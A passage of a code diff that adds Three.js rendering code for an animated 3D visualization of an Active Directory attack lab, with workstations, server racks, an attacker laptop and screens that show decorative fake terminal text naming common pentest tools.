+        mirror = new THREE.Reflector(new THREE.PlaneGeometry(120, 120), {textureWidth: 1024, textureHeight: 1024, color: 0x9aa0aa, clipBias: .003});
+        mirror.rotation.x = -Math.PI / 2; mirror.position.y = -.004; scene.add(mirror);
+        const ob = mirror.onBeforeRender; let rf = -1;
+        mirror.onBeforeRender = function (...a) { if (rf === frame) return; rf = frame; ob.apply(this, a); };
+      } catch (e) { mirror = null; }
+    }
+    const floorMat = new THREE.MeshStandardMaterial({map: tileTex, roughnessMap: roughTex, roughness: .8, metalness: .1, envMapIntensity: .35, transparent: !!mirror, opacity: mirror ? .8 : 1});
+    const floor = new THREE.Mesh(new THREE.PlaneGeometry(120, 120), floorMat);
+    floor.rotation.x = -Math.PI / 2; floor.receiveShadow = true; scene.add(floor);
+    const perfMat = new THREE.MeshStandardMaterial({map: perfTex, roughness: .6, metalness: .5});
+    const tape = new THREE.MeshBasicMaterial({color: L(0x33457a), toneMapped: false});
+    const zone = (w, d, x, z) => { [[w, .07, 0, -d / 2], [w, .07, 0, d / 2], [.07, d, -w / 2, 0], [.07, d, w / 2, 0]].forEach(([a, b, px, pz]) => { const m = new THREE.Mesh(new THREE.PlaneGeometry(a, b), tape); m.rotation.x = -Math.PI / 2; m.position.set(x + px, .006, z + pz); scene.add(m); }); };
+    zone(18, 16, .5, 0); zone(5, 4.4, -11, 7);
+
+    /* room: back walls, light bars, cable trays, ceiling fixtures */
+    const overhead = new THREE.Group(); scene.add(overhead);
+    const wallMat = new THREE.MeshStandardMaterial({map: wallTex, roughness: .85, metalness: .2});
+    const wb = new THREE.Mesh(new THREE.PlaneGeometry(60, 14), wallMat); wb.position.set(0, 7, -15); wb.receiveShadow = true; scene.add(wb);
+    const wl = new THREE.Mesh(new THREE.PlaneGeometry(60, 14), wallMat); wl.rotation.y = Math.PI / 2; wl.position.set(-23, 7, 6); wl.receiveShadow = true; scene.add(wl);
+    const base = new THREE.Mesh(new THREE.BoxGeometry(60, .05, .05), new THREE.MeshBasicMaterial({color: L(0x3d5cff).multiplyScalar(1.2), toneMapped: false})); base.position.set(0, .1, -14.95); scene.add(base);
+
+    const RB = (w, h, d, r = .02) => THREE.RoundedBoxGeometry ? new THREE.RoundedBoxGeometry(w, h, d, 3, Math.max(.001, Math.min(r, w / 2 - .002, h / 2 - .002, d / 2 - .002))) : new THREE.BoxGeometry(w, h, d);
+    const M = {
+      frame: new THREE.MeshStandardMaterial({color: L(0x15181f), roughness: .42, metalness: .75}),
+      alu: new THREE.MeshStandardMaterial({color: L(0x8e96a3), roughness: .3, metalness: 1}),
+      plastic: new THREE.MeshStandardMaterial({color: L(0x14161b), roughness: .5, metalness: .05}),
+      wood: new THREE.MeshStandardMaterial({map: woodTex, roughness: .38, metalness: .05, envMapIntensity: .7}),
+      fabric: new THREE.MeshStandardMaterial({map: fabricTex, roughness: .95, metalness: 0}),
+      ceramic: new THREE.MeshStandardMaterial({color: L(0xd8d4cc), roughness: .35, metalness: 0}),
+      tray: new THREE.MeshStandardMaterial({color: L(0xc9a22a), roughness: .5, metalness: .3}),
+      inner: new THREE.MeshStandardMaterial({color: L(0x07080b), roughness: .8, metalness: .2}),
+      glaze: new THREE.MeshStandardMaterial({color: 0x000000, roughness: .06, metalness: .2, transparent: true, opacity: .18, envMapIntensity: 1.4, depthWrite: false})
+    };
+    const add = (geo, mat, x, y, z, parent, rx = 0, ry = 0, rz = 0) => { const m = new THREE.Mesh(geo, mat); m.position.set(x, y, z); m.rotation.set(rx, ry, rz); m.castShadow = m.receiveShadow = true; parent.add(m); return m; };
+
+    /* fiber trays and light fixtures overhead */
+    const tray = (len, x, z, along) => { const g = new THREE.Group(); add(new THREE.BoxGeometry(len, .03, .5), M.tray, 0, 0, 0, g); add(new THREE.BoxGeometry(len, .14, .03), M.tray, 0, .07, -.24, g); add(new THREE.BoxGeometry(len, .14, .03), M.tray, 0, .07, .24, g); g.position.set(x, 7.6, z); if (!along) g.rotation.y = Math.PI / 2; overhead.add(g); return g; };
+    tray(19, .5, -3.3, true); tray(9, -8, 1, false);
+    for (const [x, z] of [[-6, -3.3], [0, -3.3], [6, -3.3], [-8, -2], [-8, 4]]) { const r = add(new THREE.BoxGeometry(.03, 4, .03), M.frame, x, 9.6, z, overhead); r.castShadow = false; }
+    const fixMat = new THREE.MeshBasicMaterial({color: L(0xeef3ff).multiplyScalar(2.2), toneMapped: false});
+    const shaftMat = new THREE.MeshBasicMaterial({color: L(0xb9c8ff), map: shaftTex, transparent: true, opacity: .05, blending: THREE.AdditiveBlending, depthWrite: false, side: THREE.DoubleSide, fog: false});
+    const shafts = [];
+    [[-4.5, 5.5], [4.5, 5], [1, -3.5]].forEach(([x, z]) => {
+      add(RB(2.4, .08, .4, .02), M.frame, x, 9.9, z, overhead); const f = add(new THREE.PlaneGeometry(2.3, .3), fixMat, x, 9.855, z, overhead, Math.PI / 2); f.castShadow = false;
+      const s = new THREE.Mesh(new THREE.CylinderGeometry(.6, 3.2, 9.8, 32, 1, true), shaftMat); s.scale.set(1.2, 1, .55); s.position.set(x, 4.95, z); scene.add(s); shafts.push(s);
+    });
+
+    /* live screens drawn on canvases */
+    const HEX = "0123456789abcdef";
+    const rnd = n => Array.from({length: n}, () => HEX[Math.random() * 16 | 0]).join("");
+    const makeScreen = (w, h, name) => {
+      const c = document.createElement("canvas"); c.width = w; c.height = h; const g = c.getContext("2d");
+      const tex = new THREE.CanvasTexture(c); tex.anisotropy = ANI; tex.encoding = THREE.sRGBEncoding;
+      const s = {c, g, tex, name, state: "", lines: [], t: 0};
+      const scan = () => { g.fillStyle = "rgba(0,0,0,.12)"; for (let y = 0; y < h; y += 3) g.fillRect(0, y, w, 1); const v = g.createRadialGradient(w / 2, h / 2, h * .2, w / 2, h / 2, w * .7); v.addColorStop(0, "rgba(0,0,0,0)"); v.addColorStop(1, "rgba(0,0,0,.45)"); g.fillStyle = v; g.fillRect(0, 0, w, h); };
+      s.draw = (state, scroll) => {
+        if (state === s.state && !scroll) return; s.state = state;
+        const W = w, H = h;
+        if (state === "idle" || state === "gold") {
+          const grd = g.createLinearGradient(0, 0, W, H); grd.addColorStop(0, "#0d1a3a"); grd.addColorStop(.55, "#1e3a7a"); grd.addColorStop(1, "#3b2f6e"); g.fillStyle = grd; g.fillRect(0, 0, W, H);
+          const gl = g.createRadialGradient(W * .7, H * .2, 0, W * .7, H * .2, W * .6); gl.addColorStop(0, "rgba(140,190,255,.35)"); gl.addColorStop(1, "rgba(140,190,255,0)"); g.fillStyle = gl; g.fillRect(0, 0, W, H);
+          g.fillStyle = "rgba(255,255,255,.92)"; g.beginPath(); g.arc(W / 2, H * .34, H * .1, 0, 7); g.fill();
+          g.fillStyle = "#16244a"; g.beginPath(); g.arc(W / 2, H * .32, H * .04, 0, 7); g.fill(); g.beginPath(); g.arc(W / 2, H * .43, H * .065, Math.PI, 0); g.fill();
+          g.fillStyle = "#fff"; g.font = `600 ${H * .085}px sans-serif`; g.textAlign = "center"; g.fillText(s.name, W / 2, H * .58);
+          g.fillStyle = "rgba(255,255,255,.16)"; g.fillRect(W * .3, H * .66, W * .4, H * .1); g.strokeStyle = "rgba(255,255,255,.35)"; g.strokeRect(W * .3, H * .66, W * .4, H * .1);
+          g.fillStyle = "rgba(255,255,255,.85)"; g.font = `${H * .06}px sans-serif`; g.fillText("• • • • • • •", W / 2, H * .73);
+          g.fillStyle = state === "gold" ? "#ffcf3d" : "rgba(255,255,255,.5)"; g.font = `${H * .055}px sans-serif`; g.fillText(state === "gold" ? "domain controller" : "LAB.LOCAL", W / 2, H * .9);
+          g.textAlign = "right"; g.fillStyle = "rgba(255,255,255,.7)"; g.font = `${H * .05}px sans-serif`; g.fillText("09:41", W - 10, H * .08);
+        } else if (state === "owned" || state === "atk") {
+          g.fillStyle = state === "atk" ? "#06080d" : "#140305"; g.fillRect(0, 0, W, H);
+          const fs = H * .068; g.font = `${fs}px monospace`; g.textAlign = "left";
+          if (scroll || !s.lines.length) { s.lines.push(state === "atk" ? "$ " + ["impacket", "kerbrute", "hashcat", "evil-winrm", "secretsdump"][Math.random() * 5 | 0] + " " + rnd(8) : rnd(4) + ":" + rnd(26)); if (s.lines.length > 12) s.lines.shift(); }
+          if (state === "atk") { g.fillStyle = "#11141c"; g.fillRect(0, 0, W, fs * 1.3); g.fillStyle = "#ff5f57"; g.beginPath(); g.arc(10, fs * .65, 4, 0, 7); g.fill(); g.fillStyle = "#febc2e"; g.beginPath(); g.arc(22, fs * .65, 4, 0, 7); g.fill(); g.fillStyle = "#28c840"; g.beginPath(); g.arc(34, fs * .65, 4, 0, 7); g.fill(); }
+          s.lines.forEach((l, i) => { g.fillStyle = state === "atk" ? (l.startsWith("$") ? "#ff6a5a" : "#9aa3ba") : (i === s.lines.length - 1 ? "#ffffff" : "#ff5a4a"); g.fillText(l, W * .05, fs * (i + 2.2)); });
+          if (state === "owned") { g.fillStyle = "rgba(255,61,46,.95)"; g.fillRect(0, H - fs * 1.7, W, fs * 1.7); g.fillStyle = "#fff"; g.font = `600 ${fs}px monospace`; g.fillText("CREDENTIALS DUMPED", W * .05, H - fs * .55); }
+        } else if (state === "da") {
+          const grd = g.createRadialGradient(W / 2, H / 2, 0, W / 2, H / 2, W * .6); grd.addColorStop(0, "#3a2a00"); grd.addColorStop(1, "#120c00"); g.fillStyle = grd; g.fillRect(0, 0, W, H);
+          g.fillStyle = "#ffcf3d"; g.textAlign = "center"; g.font = `700 ${H * .14}px monospace`; g.fillText("DOMAIN ADMIN", W / 2, H * .52); g.font = `${H * .07}px monospace`; g.fillText("lab\\administrator", W / 2, H * .7);
+        }
+        scan(); tex.needsUpdate = true;
+      };
+      return s;
+    };
+    const screenFace = (w, h, scr, parent, x, y, z) => {
+      const f = new THREE.Mesh(new THREE.PlaneGeometry(w, h), new THREE.MeshBasicMaterial({map: scr.tex, toneMapped: false, color: new THREE.Color(1.15, 1.15, 1.15)})); f.position.set(x, y, z); parent.add(f);
+      const gl = new THREE.Mesh(new THREE.PlaneGeometry(w, h), M.glaze); gl.position.set(x, y, z + .002); parent.add(gl);
+      return f;
+    };
+
+    /* models */
+    const mkChair = (parent, x, z, ry) => {
+      const ch = new THREE.Group(); ch.position.set(x, 0, z); ch.rotation.y = ry; parent.add(ch);
+      add(RB(.56, .09, .54, .04), M.fabric, 0, .52, 0, ch);
+      add(RB(.52, .64, .07, .035), M.fabric, 0, 1.0, .29, ch, -.1);
+      add(RB(.06, .42, .04, .015), M.frame, 0, .72, .31, ch, -.1);
+      [-.31, .31].forEach(s => { add(RB(.045, .2, .045, .012), M.frame, s, .64, .02, ch); add(RB(.08, .035, .3, .014), M.plastic, s, .75, .02, ch); });
+      add(new THREE.CylinderGeometry(.024, .024, .32, 16), M.alu, 0, .32, 0, ch);
+      add(new THREE.CylinderGeometry(.045, .06, .09, 16), M.plastic, 0, .14, 0, ch);
+      for (let i = 0; i < 5; i++) { const a = i / 5 * Math.PI * 2; add(RB(.32, .035, .05, .014), M.plastic, Math.cos(a) * .16, .075, Math.sin(a) * .16, ch, 0, -a); add(new THREE.SphereGeometry(.032, 12, 10), M.plastic, Math.cos(a) * .31, .032, Math.sin(a) * .31, ch); }
+    };
+    const mkDesk = (g, w, d, h) => {
+      add(RB(w, .05, d, .02), M.wood, 0, h, 0, g);
+      [-w / 2 + .1, w / 2 - .1].forEach(x => { [-d / 2 + .08, d / 2 - .08].forEach(z => add(RB(.055, h - .03, .055, .015), M.frame, x, (h - .03) / 2, z, g)); add(RB(.055, .04, d - .16, .012), M.frame, x, .03, 0, g); add(RB(.055, .04, d - .16, .012), M.frame, x, h - .05, 0, g); });
+      add(RB(w - .25, .14, .025, .01), M.frame, 0, h - .14, -d / 2 + .1, g);
+    };
+    const mkWorkstation = name => {
+      const g = new THREE.Group();
+      mkDesk(g, 2.4, 1.2, .92);
+      const mon = new THREE.Group(); mon.position.set(0, 0, -.3); g.add(mon);
+      add(RB(.38, .02, .25, .01), M.alu, 0, .955, 0, mon);
+      add(RB(.06, .44, .03, .012), M.alu, 0, 1.15, -.04, mon);
+      add(RB(1.42, .84, .04, .014), M.plastic, 0, 1.58, 0, mon);
+      add(RB(.3, .2, .05, .02), M.plastic, 0, 1.58, -.035, mon);
+      const scr = makeScreen(512, 300, name);
+      screenFace(1.36, .78, scr, mon, 0, 1.585, .021);
+      const kb = add(RB(.86, .025, .28, .01), M.plastic, -.1, .958, .18, g);
+      const kt = new THREE.Mesh(new THREE.PlaneGeometry(.82, .25), new THREE.MeshStandardMaterial({map: keysTex, roughness: .6})); kt.rotation.x = -Math.PI / 2; kt.position.set(-.1, .972, .18); g.add(kt);
+      const pad = new THREE.Mesh(new THREE.PlaneGeometry(.32, .26), M.fabric); pad.rotation.x = -Math.PI / 2; pad.position.set(.6, .947, .2); pad.receiveShadow = true; g.add(pad);
+      add(RB(.07, .032, .11, .016), M.plastic, .6, .962, .2, g);
+      add(new THREE.CylinderGeometry(.046, .04, .11, 24), M.ceramic, -.92, 1.0, .15, g);
+      add(new THREE.TorusGeometry(.028, .008, 8, 16, Math.PI), M.ceramic, -.966, 1.0, .15, g, 0, 0, Math.PI / 2);
+      add(RB(.22, .5, .5, .02), M.plastic, .86, .26, -.15, g);
+      const led = new THREE.Mesh(new THREE.BoxGeometry(.012, .36, .01), new THREE.MeshBasicMaterial({color: new THREE.Color(), toneMapped: false})); led.position.set(.86, .3, .102); g.add(led);
+      mkChair(g, .05, 1.0, .25);
+      const sl = new THREE.PointLight(L(0x5b7cff), .9, 3.4, 2); sl.position.set(0, 1.55, .4); g.add(sl);
+      g.userData = {screen: scr, accents: [led.material], h: 2.3, slight: sl};
+      return g;
+    };
+    const unitTex = units => ctex(cvs(256, units * 24, (g, w, h) => {
+      g.fillStyle = "#0b0c10"; g.fillRect(0, 0, w, h);
+      for (let i = 0; i < units; i++) {
+        const y = h - (i + 1) * 24, kind = (i * 7 + units) % 5;
+        g.fillStyle = kind === 4 ? "#15171c" : "#1f232b"; g.fillRect(2, y + 1, w - 4, 22);
+        g.fillStyle = "rgba(255,255,255,.08)"; g.fillRect(2, y + 1, w - 4, 1);
+        g.fillStyle = "#3a404b"; g.fillRect(4, y + 4, 6, 16); g.fillRect(w - 10, y + 4, 6, 16);
+        if (kind === 0 || kind === 1) { for (let b = 0; b < 8; b++) { const bx = 96 + b * 18; g.fillStyle = "#121419"; g.fillRect(bx, y + 4, 15, 16); g.fillStyle = "#2b303a"; g.fillRect(bx + 1, y + 5, 13, 3); g.fillStyle = "rgba(255,255,255,.12)"; g.fillRect(bx + 1, y + 16, 3, 2); } }
+        else if (kind === 2) { for (let b = 0; b < 24; b++) { const bx = 96 + (b % 12) * 12, by = y + 4 + (b / 12 | 0) * 8; g.fillStyle = "#06070a"; g.fillRect(bx, by, 9, 6); } }
+        else if (kind === 3) { g.fillStyle = "#06070a"; for (let vx = 96; vx < w - 16; vx += 6) g.fillRect(vx, y + 5, 3, 14); }
+        else { g.fillStyle = "#0e1014"; g.fillRect(96, y + 4, w - 112, 16); }
+      }
+    }));
+    const leds = [];
+    const sideCache = {};
+    const sideMat = H => sideCache[H] || (sideCache[H] = new THREE.MeshStandardMaterial({roughness: .45, metalness: .7, map: ctex(cvs(256, Math.round(H * 110), (g, w, h) => {
+      g.fillStyle = "#1a1d24"; g.fillRect(0, 0, w, h); speckle(g, w, h, 3000, .04, 1);
+      g.fillStyle = "rgba(0,0,0,.7)"; g.fillRect(w / 2 - 1, 0, 2, h);
+      for (const y0 of [h * .06, h * .82]) for (let i = 0; i < 7; i++) { g.fillStyle = "#07080a"; g.fillRect(w * .2, y0 + i * 9, w * .6, 5); g.fillStyle = "rgba(255,255,255,.07)"; g.fillRect(w * .2, y0 + i * 9 + 5, w * .6, 1); }
+      g.strokeStyle = "rgba(0,0,0,.8)"; g.lineWidth = 4; g.strokeRect(2, 2, w - 4, h - 4);
+    }))}));
+    const topMat = new THREE.MeshStandardMaterial({roughness: .5, metalness: .7, map: ctex(cvs(256, 256, (g, w, h) => { g.fillStyle = "#16191f"; g.fillRect(0, 0, w, h); g.fillStyle = "#050607"; for (let y = 40; y < h - 40; y += 10) g.fillRect(40, y, w - 80, 5); g.fillStyle = "#050607"; for (const [x, y] of [[20, 20], [w - 20, 20], [20, h - 20], [w - 20, h - 20]]) { g.beginPath(); g.arc(x, y, 8, 0, 7); g.fill(); } }))});
+    const rearMat = units => new THREE.MeshStandardMaterial({roughness: .5, metalness: .5, map: ctex(cvs(256, units * 24, (g, w, h) => {
+      g.fillStyle = "#08090c"; g.fillRect(0, 0, w, h);
+      for (let i = 0; i < units; i++) { const y = h - (i + 1) * 24; g.fillStyle = "#16181e"; g.fillRect(2, y + 1, w - 4, 22);
+        for (let f = 0; f < 3; f++) { const cx = 30 + f * 22; g.fillStyle = "#050607"; g.beginPath(); g.arc(cx, y + 12, 9, 0, 7); g.fill(); g.strokeStyle = "#2a2e36"; g.lineWidth = 1; g.beginPath(); g.arc(cx, y + 12, 6, 0, 7); g.stroke(); }
+        g.fillStyle = "#2b3038"; g.fillRect(110, y + 5, 26, 14); g.fillStyle = "#3dff9a"; g.fillRect(140, y + 8, 3, 3);
+        g.fillStyle = ["#2a6ad0", "#d0a02a", "#9aa3b5"][i % 3]; for (let c = 0; c < 4; c++) g.fillRect(160 + c * 18, y + 6, 10, 12); }
+    }))});
+    const mkRack = (name, units) => {
+      const g = new THREE.Group(), H = units * .1 + .3;
+      [-.625, .625].forEach(x => add(RB(.05, H, 1.2, .012), sideMat(H), x, H / 2, 0, g));
+      const top = new THREE.Mesh(new THREE.PlaneGeometry(1.2, 1.1), topMat); top.rotation.x = -Math.PI / 2; top.position.set(0, H + .001, 0); g.add(top);
+      add(RB(1.3, .06, 1.2, .015), M.frame, 0, H - .03, 0, g);
+      add(RB(1.3, .1, 1.2, .012), M.frame, 0, .05, 0, g);
+      add(new THREE.BoxGeometry(1.2, H - .16, .02), M.inner, 0, H / 2, -.56, g);
+      const fasc = new THREE.Mesh(new THREE.PlaneGeometry(1.16, units * .1), new THREE.MeshStandardMaterial({map: unitTex(units), roughness: .45, metalness: .55})); fasc.position.set(0, .15 + units * .05, .5); g.add(fasc);
+      [-.57, .57].forEach(x => add(RB(.035, H - .2, .035, .008), M.alu, x, H / 2, .52, g));
+      const ledGeo = new THREE.BoxGeometry(.03, .016, .01);
+      const n = units * 5, mesh = new THREE.InstancedMesh(ledGeo, new THREE.MeshBasicMaterial({toneMapped: false}), n);
+      const m4 = new THREE.Matrix4(), col = new THREE.Color();
+      let k = 0;
+      for (let i = 0; i < units; i++) for (let j = 0; j < 5; j++) { m4.makeTranslation(-.46 + j * .05, .2 + i * .1, .508); mesh.setMatrixAt(k, m4); mesh.setColorAt(k, col.set(j === 0 ? 0x3dff9a : 0x6fd3ff).convertSRGBToLinear().multiplyScalar(1.6)); k++; }
+      mesh.instanceMatrix.needsUpdate = true; if (mesh.instanceColor) mesh.instanceColor.needsUpdate = true;
+      g.add(mesh);
+      const doorMat = new THREE.MeshStandardMaterial({color: L(0x101318), roughness: .4, metalness: .85, alphaMap: holes.clone(), transparent: true, depthWrite: false, side: THREE.DoubleSide});
+      doorMat.alphaMap.needsUpdate = true; doorMat.alphaMap.repeat.set(34, (H - .12) * 30);
+      const door = new THREE.Mesh(new THREE.PlaneGeometry(1.22, H - .14), doorMat); door.position.set(0, H / 2, .63); g.add(door);
+      [[0, H - .05, 1.24, .05], [0, .09, 1.24, .05]].forEach(([x, y, w, h]) => add(RB(w, h, .03, .01), M.frame, x, y, .63, g));
+      [-.615, .615].forEach(x => add(RB(.04, H - .1, .03, .01), M.frame, x, H / 2, .63, g));
+      const rear = new THREE.Mesh(new THREE.PlaneGeometry(1.16, units * .1), rearMat(units)); rear.rotation.y = Math.PI; rear.position.set(0, .15 + units * .05, -.545); g.add(rear);
+      const back = new THREE.Mesh(new THREE.PlaneGeometry(1.22, H - .14), doorMat); back.rotation.y = Math.PI; back.position.set(0, H / 2, -.63); g.add(back);
+      [[0, H - .05, 1.24, .05], [0, .09, 1.24, .05]].forEach(([x, y, w, h]) => add(RB(w, h, .03, .01), M.frame, x, y, -.63, g));
+      [-.615, .615].forEach(x => add(RB(.04, H - .1, .03, .01), M.frame, x, H / 2, -.63, g));
+      add(RB(.035, .36, .05, .015), M.alu, .53, H / 2, .66, g);
+      const plate = makeScreen(256, 64, name);
+      const pl = new THREE.Mesh(new THREE.PlaneGeometry(.86, .2), new THREE.MeshBasicMaterial({map: plate.tex, toneMapped: false})); pl.position.set(0, H - .2, .655); g.add(pl);
+      const strip = new THREE.Mesh(new THREE.BoxGeometry(1.28, .025, .025), new THREE.MeshBasicMaterial({color: new THREE.Color(), toneMapped: false})); strip.position.set(0, H + .015, .58); g.add(strip);
+      const tile = new THREE.Mesh(new THREE.PlaneGeometry(1.3, 1.3), perfMat); tile.rotation.x = -Math.PI / 2; tile.position.set(0, .003, 1.35); tile.receiveShadow = true; g.add(tile);
+      leds.push({mesh, n});
+      g.userData = {screen: plate, leds: mesh, ledN: n, accents: [strip.material], h: H};
+      return g;
+    };
+    const mkAttacker = () => {
+      const g = new THREE.Group();
+      mkDesk(g, 1.8, 1, .78);
+      add(RB(1.0, .035, .68, .025), M.alu, 0, .823, .06, g);
+      const kt = new THREE.Mesh(new THREE.PlaneGeometry(.86, .3), new THREE.MeshStandardMaterial({map: keysTex, roughness: .6})); kt.rotation.x = -Math.PI / 2; kt.position.set(0, .842, -.02, g); g.add(kt);
+      add(RB(.32, .005, .2, .002), M.plastic, 0, .842, .26, g);
+      const scr = makeScreen(512, 320, "kali");
+      const lid = new THREE.Group(); lid.position.set(0, .84, -.27); lid.rotation.x = -.3; g.add(lid);
+      add(RB(1.0, .66, .025, .025), M.alu, 0, .33, 0, lid);
+      screenFace(.94, .58, scr, lid, 0, .335, .014);
+      add(new THREE.CylinderGeometry(.033, .033, .13, 20), new THREE.MeshStandardMaterial({color: L(0x0e1015), roughness: .25, metalness: .9}), .7, .87, .2, g);
+      mkChair(g, 0, .95, -.15);
+      const glow = new THREE.PointLight(L(0xff3d2e), 2.2, 4.5, 2); glow.position.set(0, 1.25, .55); g.add(glow);
+      g.userData = {screen: scr, accents: [], h: 1.6};
+      return g;
+    };
+
+    const N = {
+      kali:    {x:-11, z:7,   label:"kali · attacker", make: mkAttacker},
+      mturner: {x:-4,  z:4,   label:"mturner", make: () => mkWorkstation("mturner")},
+      jsmith:  {x:.5,  z:5.2, label:"jsmith", make: () => mkWorkstation("jsmith")},
+      bwilson: {x:5,   z:4,   label:"bwilson", make: () => mkWorkstation("bwilson")},
+      svc_web: {x:-2.5,z:-1,  label:"svc_web", make: () => mkRack("svc_web", 18)},
+      svc_sql: {x:4,   z:-1.2,label:"svc_sql", make: () => mkRack("svc_sql", 18)},
+      dc01:    {x:.5,  z:-5.4,label:"DC01 · 192.168.56.10", make: () => mkRack("DC01", 30)}
+    };
+    const C = {base: L(0x1c2336), red: L(0xff3d2e), gold: L(0xffcf3d), dim: L(0x4a5778), dust: L(0x8090c0), cyan: L(0x6fd3ff), ok: L(0x5b7cff), scr: L(0x4a6cff)};
+    const labels = $("labels");
+    for (const [id, n] of Object.entries(N)) {
+      n.obj = n.make(); n.obj.position.set(n.x, 0, n.z); n.obj.userData.id = id; scene.add(n.obj);
+      n.pos = new THREE.Vector3(n.x, n.obj.userData.h + .45, n.z);
+      n.el = document.createElement("span"); n.el.className = "lab"; n.el.textContent = n.label; labels.append(n.el);
+      n.col = C.dim.clone(); n.scrollT = 0;
+      n.obj.userData.screen.draw(id === "kali" ? "atk" : "idle");
+    }
+    /* DC ring and beam */
+    const ringMat = new THREE.MeshBasicMaterial({color: C.dim.clone(), toneMapped: false});
+    const dcRing = new THREE.Mesh(new THREE.TorusGeometry(1.7, .03, 8, 128), ringMat); dcRing.rotation.x = Math.PI / 2; dcRing.position.set(N.dc01.x, .05, N.dc01.z + .2); scene.add(dcRing);
+    const beam = new THREE.Mesh(new THREE.CylinderGeometry(.75, .75, 30, 48, 1, true), new THREE.MeshBasicMaterial({color: C.gold.clone(), map: shaftTex, transparent: true, opacity: 0, side: THREE.DoubleSide, depthWrite: false, toneMapped: false, blending: THREE.AdditiveBlending}));
+    beam.rotation.z = Math.PI; beam.position.set(N.dc01.x, 15, N.dc01.z); scene.add(beam);
+
+    /* data lines on the floor with light pulses */
+    const pulseTex = (() => { const c = document.createElement("canvas"); c.width = 256; c.height = 4; const g = c.getContext("2d"); const grd = g.createLinearGradient(0, 0, 256, 0); grd.addColorStop(0, "#2a2a2a"); grd.addColorStop(.72, "#2a2a2a"); grd.addColorStop(.86, "#fff"); grd.addColorStop(.9, "#fff"); grd.addColorStop(1, "#2a2a2a"); g.fillStyle = grd; g.fillRect(0, 0, 256, 4); const t = new THREE.CanvasTexture(c); t.wrapS = THREE.RepeatWrapping; return t; })();
+    const sheath = new THREE.MeshStandardMaterial({color: L(0x0b0d12), roughness: .55, metalness: .3});
+    const E = [["kali","mturner"],["kali","jsmith"],["kali","bwilson"],["mturner","jsmith"],["jsmith","bwilson"],["mturner","svc_web"],["jsmith","svc_web"],["svc_web","dc01"],["svc_sql","dc01"],["bwilson","svc_sql"],["kali","dc01"]];
+    const edges = E.map(([a, b]) => {
+      const A = N[a], B = N[b];
+      const s = new THREE.Vector3(A.x, .045, A.z), t = new THREE.Vector3(B.x, .045, B.z);
+      const mid = s.clone().lerp(t, .5); const nrm = new THREE.Vector3(-(t.z - s.z), 0, t.x - s.x).normalize().multiplyScalar(.6); mid.add(nrm);
+      const curve = new THREE.CatmullRomCurve3([s, mid, t]);
+      const tex = pulseTex.clone(); tex.needsUpdate = true; tex.repeat.set(Math.max(1, s.distanceTo(t) / 4), 1);
+      const ghost = a === "kali" && b !== "mturner";
+      const mat = new THREE.MeshBasicMaterial({color: C.base.clone(), map: tex, transparent: true, opacity: ghost ? 0 : 1, toneMapped: false});
+      const tube = new THREE.Mesh(new THREE.TubeGeometry(curve, 64, .022, 8, false), mat); scene.add(tube);
+      if (!ghost) { const sh = new THREE.Mesh(new THREE.TubeGeometry(curve, 64, .045, 10, false), sheath); sh.position.y = -.012; sh.receiveShadow = true; scene.add(sh); }
+      return {a, b, mat, tex, ghost};
+    });
+
+    /* dust in the light */
+    const dustN = 1400, dustPos = new Float32Array(dustN * 3);
+    for (let i = 0; i < dustN; i++) { dustPos[i * 3] = (Math.random() - .5) * 46; dustPos[i * 3 + 1] = Math.random() * 10; dustPos[i * 3 + 2] = (Math.random() - .5) * 40; }
+    const dustGeo = new THREE.BufferGeometry(); dustGeo.setAttribute("position", new THREE.BufferAttribute(dustPos, 3));
+    const dustMat = new THREE.PointsMaterial({color: C.dust.clone(), map: glowTex, size: .07, transparent: true, opacity: .55, depthWrite: false, blending: THREE.AdditiveBlending});
+    const dust = new THREE.Points(dustGeo, dustMat); scene.add(dust);
+
+    /* packets: glowing cores, halos, trails and impact rings */
+    const pktGeo = new THREE.SphereGeometry(.11, 24, 24);
+    const TRAIL = 28;
+    const mkPkt = hex => {
+      const col = L(hex).multiplyScalar(2.2);
+      const m = new THREE.Mesh(pktGeo, new THREE.MeshBasicMaterial({color: col, toneMapped: false})); m.visible = false; scene.add(m);
+      const halo = new THREE.Sprite(new THREE.SpriteMaterial({map: glowTex, color: L(hex), transparent: true, blending: THREE.AdditiveBlending, depthWrite: false, opacity: .9})); halo.scale.set(1.3, 1.3, 1); m.add(halo);
+      const tg = new THREE.BufferGeometry(); tg.setAttribute("position", new THREE.BufferAttribute(new Float32Array(TRAIL * 3), 3));
+      const trail = new THREE.Line(tg, new THREE.LineBasicMaterial({color: L(hex).multiplyScalar(1.5), transparent: true, opacity: .8, toneMapped: false})); trail.visible = false; trail.frustumCulled = false; scene.add(trail);
+      const ring = new THREE.Mesh(new THREE.RingGeometry(.92, 1, 96), new THREE.MeshBasicMaterial({color: L(hex).multiplyScalar(1.6), transparent: true, opacity: 0, side: THREE.DoubleSide, toneMapped: false, depthWrite: false})); ring.rotation.x = -Math.PI / 2; scene.add(ring);
+      return {m, trail, ring, lc: L(hex)};
+    };
+    const scan = new THREE.Mesh(new THREE.RingGeometry(.97, 1, 160), new THREE.MeshBasicMaterial({color: C.cyan.clone().multiplyScalar(1.6), transparent: true, opacity: 0, side: THREE.DoubleSide, toneMapped: false, depthWrite: false}));
+    scan.rotation.x = -Math.PI / 2; scan.position.set(N.kali.x, .06, N.kali.z); scene.add(scan);
+
+    /* shadows on everything solid */
+    scene.traverse(o => { if (o.isMesh && o.material && o.material.isMeshStandardMaterial && !o.material.transparent) { o.castShadow = o !== floor && o !== wb && o !== wl; o.receiveShadow = true; } });
+
+    /* post: ambient occlusion, depth of field, bloom, film grade, anti aliasing */
+    let fxList = null;
+    const fx = () => { if (fxList) return fxList; fxList = []; scene.traverse(o => { if (o.isPoints || o.isLine || o.isSprite || (o.isMesh && o.material && o.material.transparent && o !== floor)) fxList.push(o); }); if (mirror) fxList.push(mirror); return fxList; };
+    const hideFx = () => { const l = fx(), st = l.map(o => o.visible); l.forEach(o => { o.visible = false; }); return () => l.forEach((o, i) => { o.visible = st[i]; }); };
+    let composer = null, bloom = null, ssao = null, bokeh = null, grade = null, fxaa = null;
+    const GradeShader = {
+      uniforms: {tDiffuse: {value: null}, time: {value: 0}, res: {value: new THREE.Vector2(1, 1)}, vig: {value: .55}, grain: {value: .035}, ca: {value: .3}, red: {value: 0}},
+      vertexShader: "varying vec2 vUv; void main(){ vUv = uv; gl_Position = projectionMatrix * modelViewMatrix * vec4(position, 1.); }",
+      fragmentShader: [
+        "uniform sampler2D tDiffuse; uniform float time, vig, grain, ca, red; uniform vec2 res; varying vec2 vUv;",
